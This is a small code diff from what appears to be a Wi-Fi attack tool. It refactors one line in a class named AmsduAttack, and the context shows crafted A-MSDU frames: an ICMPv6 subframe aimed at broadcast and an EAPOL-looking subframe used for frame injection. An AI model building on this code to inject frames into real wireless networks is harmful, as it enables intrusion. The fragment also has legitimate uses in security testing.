@@ -172,7 +172,7 @@ vector<uint8_t> AmsduAttack::build_amsdu_payload() const {
     ipv6.insert(ipv6.end(), icmpv6.begin(), icmpv6.end());
     vector sf2_data(SNAP_IPV6, SNAP_IPV6 + 8);
     sf2_data.insert(sf2_data.end(), ipv6.begin(), ipv6.end());
-    const MacAddr bcast("ff:ff:ff:ff:ff:ff");
+    const MacAddr bcast = MacAddr::broadcast();
     const MacAddr ap_mac = ap.get(SK::mac);
     auto sf2 = build_subframe(bcast, ap_mac, sf2_data, true);
     // ---- subframe 1: EAPOL-looking (first 8 bytes = AA AA 03 00 00 00 88 8E) ----
